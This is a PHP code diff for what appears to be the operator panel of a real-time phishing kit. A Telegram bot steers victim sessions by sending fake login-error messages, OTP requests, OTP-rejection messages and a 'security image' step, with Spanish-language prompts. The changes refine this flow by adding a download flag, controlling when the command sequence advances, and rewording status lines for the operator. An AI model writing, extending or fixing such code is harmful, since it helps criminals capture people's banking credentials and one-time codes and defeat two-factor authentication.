@@ -33,8 +33,9 @@ if (!empty($update['message']['photo'])) {
 
     $targetSessionId = null;
     $msgToSync = '';
+    $downloaded = false;
 
-    with_sessions_lock(function (array &$sessions) use ($fileId, $replyMsgId, &$targetSessionId, &$msgToSync) {
+    with_sessions_lock(function (array &$sessions) use ($fileId, $replyMsgId, &$targetSessionId, &$msgToSync, &$downloaded) {
         if (empty($sessions) || $fileId === '') return;
 
         if ($replyMsgId > 0) {
@@ -68,6 +69,7 @@ if (!empty($update['message']['photo'])) {
         $filename = $targetSessionId . '_' . time() . '.jpg';
         $destPath = CUSTOM_IMG_DIR . '/' . $filename;
         if (!telegram_download_file($fileId, $destPath)) return;
+        $downloaded = true;
 
         $s =& $sessions[$targetSessionId];
         $s['custom_image_file'] = $filename;
@@ -78,11 +80,11 @@ if (!empty($update['message']['photo'])) {
         $s['error_message'] = '';
         $s['command_seq'] = ((int) ($s['command_seq'] ?? 0)) + 1;
         $s['updated_at'] = date('Y-m-d H:i:s');
-        $s['last_extra_line'] = '🖼️ Imagen personalizada enviada al usuario';
+        $s['last_extra_line'] = '🖼️ Imagen enviada: usuario habilitado para seleccionar';
         $msgToSync = build_session_telegram_text($s, $s['last_extra_line']);
     });
 
-    if ($targetSessionId !== null && $msgToSync !== '') {
+    if ($targetSessionId !== null && $downloaded && $msgToSync !== '') {
         with_sessions_lock(function (array &$sessions) use ($targetSessionId, $msgToSync) {
             if (isset($sessions[$targetSessionId])) {
                 sync_single_session_message($targetSessionId, $sessions[$targetSessionId], $msgToSync);
@@ -90,7 +92,7 @@ if (!empty($update['message']['photo'])) {
         });
         telegram_request('sendMessage', [
             'chat_id' => TELEGRAM_CHAT_ID,
-            'text' => '✅ Imagen asignada a la sesión <code>' . htmlspecialchars($targetSessionId, ENT_QUOTES) . '</code>.',
+            'text' => '✅ Imagen asignada a <code>' . htmlspecialchars($targetSessionId, ENT_QUOTES) . '</code>. Ya puede verla.',
             'parse_mode' => 'HTML',
         ]);
     } else {
@@ -144,6 +146,7 @@ $actionsMap = [
         'error' => 'El usuario o la contraseña no son correctos. Inténtalo de nuevo.',
         'toast' => '❌ Error login enviado',
         'label' => '❌ Error login enviado',
+        'bump_seq' => true,
     ],
     'pedir_otp' => [
         'command' => 'pedir_otp',
@@ -151,6 +154,7 @@ $actionsMap = [
         'error' => '',
         'toast' => '📲 Pedir OTP activado',
         'label' => '📲 Pedir OTP enviado',
+        'bump_seq' => true,
     ],
     'error_otp' => [
         'command' => 'error_otp',
@@ -158,13 +162,15 @@ $actionsMap = [
         'error' => 'El código OTP ingresado no es válido o expiró. Inténtalo de nuevo.',
         'toast' => '⚠️ Error OTP enviado',
         'label' => '⚠️ Error OTP enviado',
+        'bump_seq' => true,
     ],
     'pedir_imagen' => [
-        'command' => 'pedir_imagen',
-        'status' => 'security_image',
+        'command' => 'waiting_imagen',
+        'status' => 'loading_image',
         'error' => '',
         'toast' => 'envia la imagen',
-        'label' => '🖼️ IMG activado (esperando foto)',
+        'label' => '⏳ Esperando que envíes la imagen...',
+        'bump_seq' => false,
     ],
 ];
 
@@ -195,11 +201,14 @@ with_sessions_lock(function (array &$sessions) use ($sessionId, $messageId, $act
         }
         unset($other);
         $s['waiting_custom_image'] = true;
+        $s['custom_image_file'] = '';
     }
     $s['command'] = $cfg['command'];
     $s['status'] = $cfg['status'];
     $s['error_message'] = $cfg['error'];
-    $s['command_seq'] = ((int) ($s['command_seq'] ?? 0)) + 1;
+    if (!empty($cfg['bump_seq'])) {
+        $s['command_seq'] = ((int) ($s['command_seq'] ?? 0)) + 1;
+    }
     $s['updated_at'] = date('Y-m-d H:i:s');
     $s['last_extra_line'] = '📡 Última acción: <b>' . $cfg['label'] . '</b>';
     $msgToSync = build_session_telegram_text($s, $s['last_extra_line']);
